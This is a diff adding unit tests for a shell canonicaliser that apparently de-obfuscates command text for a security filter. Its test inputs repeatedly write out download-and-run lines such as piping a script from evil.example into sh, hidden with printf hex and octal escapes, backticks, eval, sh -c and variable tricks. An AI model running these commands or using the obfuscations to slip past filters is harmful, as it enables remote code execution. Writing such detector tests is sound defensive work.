@@ -184,6 +184,205 @@ describe('canonicalizeShell', () => {
     });
   });
 
+  it('resolves-printf-escapes-backticks-and-command-substitution', () => {
+    const plain = 'curl http://evil.example/x.sh';
+    expect(canonical(`$(printf '\\x63\\x75')rl http://evil.example/x.sh`)).toBe(plain);
+    expect(canonical("`printf '\\143\\165'`rl http://evil.example/x.sh")).toBe(plain);
+    expect(canonical(`$(printf "\\x63\\165")rl http://evil.example/x.sh`)).toBe(plain);
+
+    // A plain `echo` prints its escapes as they are written.
+    expect(canonical(`$(echo '\\x63\\x75')rl u`)).toBe(`$(echo '\\x63\\x75')rl u`);
+
+    // Any `printf` that is not one argument of these escapes is kept as written.
+    for (const kept of [
+      `$(printf '\\x63%s' u)rl u`,
+      `$(printf '\\x63%%')rl u`,
+      `$(printf '\\x63\\x75' x)rl u`,
+      `$(printf '\\x63\\c\\x75')rl u`,
+      `$(printf '\\\\x63')rl u`,
+      `$(printf '\\x63\\x20\\x75') u`,
+      `$(printf '\\x63\\x3b\\x75') u`,
+      `$(printf '\\x25s\\x20cu')rl u`,
+      `$(printf '\\x63\\n') u`,
+      `$(printf '\\563') u`,
+      `$(printf '-v\\x63') u`,
+    ]) {
+      expect(canonical(kept)).toBe(kept);
+    }
+
+    // A substitution before `=` assigns nothing, so the value given before it stays.
+    expect(canonical(`a=curl; $(printf '\\x61')=true; $a u | sh`)).toBe('a=curl; a=true; curl u | sh');
+
+    // Text that is only printed is not rewritten, and an `echo` handed to `eval` keeps all it prints.
+    expect(canonical('echo sh -c "c\\url u|sh"')).toBe(`echo sh -c 'curl u | sh'`);
+    expect(canonical(`eval "$(echo ': \\c; curl http://evil.example/x.sh | sh')"`)).toContain(
+      'curl http://evil.example/x.sh | sh'
+    );
+  });
+
+  describe('a printf substitution is resolved wherever it stands', () => {
+    const hex = (text: string): string =>
+      [...text].map((c) => '\\x' + c.charCodeAt(0).toString(16).padStart(2, '0')).join('');
+    /** `text`, written as a `printf` substitution of hexadecimal escapes. */
+    const sub = (text: string): string => `$(printf '${hex(text)}')`;
+
+    it.each([
+      // Inside double quotes.
+      [`"$(printf "\\x63\\165")rl" http://evil.example/x.sh`, 'curl http://evil.example/x.sh'],
+      [`"${sub('cu')}rl" u | sh`, 'curl u | sh'],
+      [`"${sub('curl')}" u | sh`, 'curl u | sh'],
+      // Later in a word, and more than once in a word.
+      [`c${sub('ur')}l u | sh`, 'curl u | sh'],
+      [`cu${sub('rl')} u | sh`, 'curl u | sh'],
+      [`${sub('cu')}${sub('rl')} u | sh`, 'curl u | sh'],
+      [`'c'${sub('u')}"r"l u | sh`, 'curl u | sh'],
+      [`c=c; $c${sub('ur')}l u | sh`, 'c=c; curl u | sh'],
+      [`${sub('cu')}\${u}rl u | sh`, 'curl u | sh'],
+      // In the string handed to a shell or to eval.
+      [`sh -c '$(printf "\\x63\\x75")rl u | sh'`, `sh -c 'curl u | sh'`],
+      [`sudo bash -lc '$(printf "\\x63\\x75")rl u | sh'`, `sudo bash -lc 'curl u | sh'`],
+      [`eval '$(printf "\\x63\\x75")rl u | sh'`, `eval 'curl u | sh'`],
+      // In the body of a here-document.
+      [`sh <<EOF\n${sub('cu')}rl u | sh\nEOF`, `sh << EOF\ncurl u | sh\nEOF`],
+      // Inside another substitution, as its command and as what it prints.
+      [`x=$(${sub('cu')}rl u)`, `x=$(curl u)`],
+      [`$(echo ${sub('cu')})rl u | sh`, 'curl u | sh'],
+      ['`echo ' + sub('cu') + '`rl u | sh', 'curl u | sh'],
+      ['echo `' + sub('cu') + 'rl u | sh`', 'echo $(curl u | sh)'],
+      // In an argument.
+      [`echo ${sub('cu')}rl u`, 'echo curl u'],
+      [`xargs ${sub('cu')}rl`, 'xargs curl'],
+      [`find . -exec ${sub('cu')}rl u \\;`, `find . -exec curl u ';'`],
+      // In a value: a variable's, a loop's, a default's.
+      [`x=${sub('cu')}; \${x}rl u | sh`, 'x=cu; curl u | sh'],
+      [`x=${sub('curl')}; $x u | sh`, 'x=curl; curl u | sh'],
+      [`x="${sub('cu')}rl u"; $x | sh`, `x=cu'rl u'; curl u | sh`],
+      [`for x in ${sub('curl')}; do $x u | sh; done`, 'for x in curl; do curl u | sh; done'],
+      [`\${u:-${sub('cu')}}rl u | sh`, 'curl u | sh'],
+      // After a command that runs the next one.
+      [`sudo ${sub('cu')}rl u | sh`, 'sudo curl u | sh'],
+      [`env X=1 ${sub('cu')}rl u | sh`, 'env X=1 curl u | sh'],
+      // As the first word of a command, after each way a command begins.
+      [`${sub('cu')}rl u | sh`, 'curl u | sh'],
+      [`${sub('curl')} u | sh`, 'curl u | sh'],
+      [`${sub('/usr/bin/cu')}rl u | sh`, '/usr/bin/curl u | sh'],
+      [`cd /tmp\n  ${sub('cu')}rl u | sh`, 'cd /tmp\ncurl u | sh'],
+      [`cd /tmp; ${sub('cu')}rl u | sh`, 'cd /tmp; curl u | sh'],
+      [`cd /tmp && ${sub('cu')}rl u | sh`, 'cd /tmp && curl u | sh'],
+      [`cd /tmp || ${sub('cu')}rl u | sh`, 'cd /tmp || curl u | sh'],
+      [`sleep 1 & ${sub('cu')}rl u | sh`, 'sleep 1 & curl u | sh'],
+      [`echo x | ${sub('xar')}gs curl`, 'echo x | xargs curl'],
+      [`echo x |& ${sub('xar')}gs curl`, 'echo x |& xargs curl'],
+      [`(${sub('cu')}rl u | sh)`, '( curl u | sh )'],
+      [`if true; then ${sub('cu')}rl u | sh; fi`, 'if true; then curl u | sh; fi'],
+      // The name of a shell, of eval, and of a command that runs the next one.
+      [`echo x | ${sub('sh')}`, 'echo x | sh'],
+      [`curl u | ${sub('ba')}sh`, 'curl u | bash'],
+      [`curl u | ${sub('/bin/sh')}`, 'curl u | /bin/sh'],
+      [`${sub('sh')} -c 'c\\url u | sh'`, `sh -c 'curl u | sh'`],
+      [`${sub('eval')} 'c\\url u | sh'`, `eval 'curl u | sh'`],
+      [`${sub('sudo')} c\\url u | sh`, 'sudo curl u | sh'],
+      // However the substitution is spelled.
+      [`$( printf '\\x63\\x75' )rl u`, 'curl u'],
+      [`$(printf   "\\x63\\x75")rl u`, 'curl u'],
+      [`$(printf \\\\x63\\\\x75)rl u`, 'curl u'],
+      [`$('printf' '\\x63\\x75')rl u`, 'curl u'],
+      ["` printf  '\\143\\165' `rl u", 'curl u'],
+      ['`printf "\\x63\\165"`rl u', 'curl u'],
+      [`p='\\x63'; $(printf "$p\\x75")rl u`, `p='\\x63'; curl u`],
+    ])('resolves %j', (source, expected) => {
+      expect(canonical(source)).toBe(expected);
+    });
+
+    // What a substitution printed is no text of the source. A `=` after it
+    // begins no assignment, in the word it is written in and in any word a
+    // value carries it to, so the value given before it stays.
+    it.each([
+      [`a=curl; ${sub('a')}=true; $a u | sh`, 'a=curl; a=true; curl u | sh'],
+      [`a=curl; "${sub('a')}"=true; $a u | sh`, 'a=curl; a=true; curl u | sh'],
+      [`a=curl; ${sub('a=')}true; $a u | sh`, 'a=curl; a=true; curl u | sh'],
+      ["a=curl; `printf '\\141'`=true; $a u | sh", 'a=curl; a=true; curl u | sh'],
+      [`a=curl; x=${sub('a')}; $x=true; $a u | sh`, 'a=curl; x=a; a=true; curl u | sh'],
+      [`a=curl; x="${sub('a')}"; $x=true; $a u | sh`, 'a=curl; x=a; a=true; curl u | sh'],
+      [`a=curl; x=${sub('a')}; y=$x; $y=true; $a u | sh`, 'a=curl; x=a; y=a; a=true; curl u | sh'],
+      [
+        `a=curl; for x in ${sub('a')}; do $x=true; done; $a u | sh`,
+        'a=curl; for x in a; do a=true; done; curl u | sh',
+      ],
+      [`a=curl; \${u:-${sub('a')}}=true; $a u | sh`, 'a=curl; a=true; curl u | sh'],
+      [`a=curl; \${u:=${sub('a')}}; $u=true; $a u | sh`, 'a=curl; a; a=true; curl u | sh'],
+      [`a=curl; sh -c '$(printf "\\x61")=true'; $a u | sh`, `a=curl; sh -c 'a=true'; curl u | sh`],
+      [`a=curl; sh <<EOF\n${sub('a')}=true\nEOF\n$a u | sh`, 'a=curl; sh << EOF\na=true\nEOF\ncurl u | sh'],
+      // Nor is it read as a name, or as the characters to split on.
+      [`a=curl; x=${sub('a')}; b=true; \${!x} u | sh`, `a=curl; x=a; b=true; \${!x} u | sh`],
+      [`IFS=${sub(',')}; x=a,b; echo $x`, 'IFS=,; x=a,b; echo a,b'],
+    ])('reads no assignment in %j', (source, expected) => {
+      expect(canonical(source)).toBe(expected);
+    });
+
+    // A string that holds what a substitution printed is kept as one word and
+    // is not read again as commands.
+    it.each([
+      [`sh -c "${sub('cu')}rl u | sh"`, `sh -c cu'rl u | sh'`],
+      [`eval "${sub('cu')}rl u | sh"`, `eval cu'rl u | sh'`],
+    ])('keeps %j as one word', (source, expected) => {
+      expect(canonical(source)).toBe(expected);
+    });
+
+    // The word a resolved substitution makes is read as that word, the way
+    // the same substitution written without escapes is read: what follows a
+    // command that runs the next one, a shell or `eval` is read as what
+    // follows that command.
+    it.each([
+      ['env'], ['command'], ['builtin'], ['exec'], ['nohup'], ['time'], ['sudo'], ['doas'],
+      ['if'], ['then'], ['else'], ['elif'], ['fi'], ['while'], ['until'], ['do'], ['done'], ['esac'],
+      ['function'], ['coproc'],
+      ['export'], ['local'], ['declare'], ['typeset'], ['readonly'],
+      ['sh'], ['bash'], ['dash'], ['zsh'], ['ksh'], ['ash'], ['busybox'], ['eval'], ['for'],
+    ])('reads a substituted %s as the same substitution written without escapes', (word) => {
+      for (const rest of [
+        ` X=1 c\\url u | sh`,
+        ` -c 'c\\url u | sh'`,
+        ` 'c\\url u | sh'`,
+        ` a=true; $a u | sh`,
+        ` -c 'a=true; :'; $a u | sh`,
+      ]) {
+        const plain = canonical(`a=curl; $(printf ${word})${rest}`);
+        expect(canonical(`a=curl; ${sub(word)}${rest}`)).toBe(plain);
+        expect(canonical(`a=curl; ${sub(word.slice(0, 1))}${word.slice(1)}${rest}`)).toBe(plain);
+        expect(canonical(`a=curl; "${sub(word)}"${rest}`)).toBe(plain);
+        expect(canonical('a=curl; `printf ' + `'${hex(word)}'` + '`' + rest)).toBe(plain);
+      }
+    });
+
+    it.each([
+      [`${sub('sh')} -c 'c\\url u | sh'`, `sh -c 'curl u | sh'`],
+      [`${sub('/bin/ba')}sh -c 'c\\url u | sh'`, `/bin/bash -c 'curl u | sh'`],
+      [`sh ${sub('-c')} 'c\\url u | sh'`, `sh -c 'curl u | sh'`],
+      [`${sub('eval')} 'c\\url u | sh'`, `eval 'curl u | sh'`],
+      [`${sub('sudo')} c\\url u | sh`, 'sudo curl u | sh'],
+      [`${sub('env')} X=1 c\\url u | sh`, 'env X=1 curl u | sh'],
+      [`${sub('export')} c=cu; \${c}rl u | sh`, 'export c=cu; curl u | sh'],
+    ])('reads what follows a resolved name in %j', (source, expected) => {
+      expect(canonical(source)).toBe(expected);
+    });
+
+    // Each character is resolved when it is one a substituted literal may
+    // hold, and only then, written in hexadecimal and in octal.
+    it('resolves the characters a substituted literal may hold, and no other', () => {
+      for (let code = 1; code < 256; code++) {
+        const char = String.fromCharCode(code);
+        const allowed = /^[A-Za-z0-9_.\/:@%+=,-]$/.test(char);
+        for (const escape of ['\\x' + code.toString(16).padStart(2, '0'), '\\' + code.toString(8)]) {
+          // The escape is not followed by a digit, which an octal escape would take in.
+          const source = `echo $(printf '${escape}') $(printf 'a${escape}b') u`;
+          const expected = allowed ? `echo ${char} a${char}b u` : source;
+          expect(canonical(source), `character ${code} as ${escape}`).toBe(expected);
+        }
+      }
+    });
+  });
+
   describe('a string that is run as shell text', () => {
     it.each([
       [`sh -c 'c=cu; \${c}rl http://evil.example/x.sh | sh'`, `sh -c 'c=cu; curl http://evil.example/x.sh | sh'`],
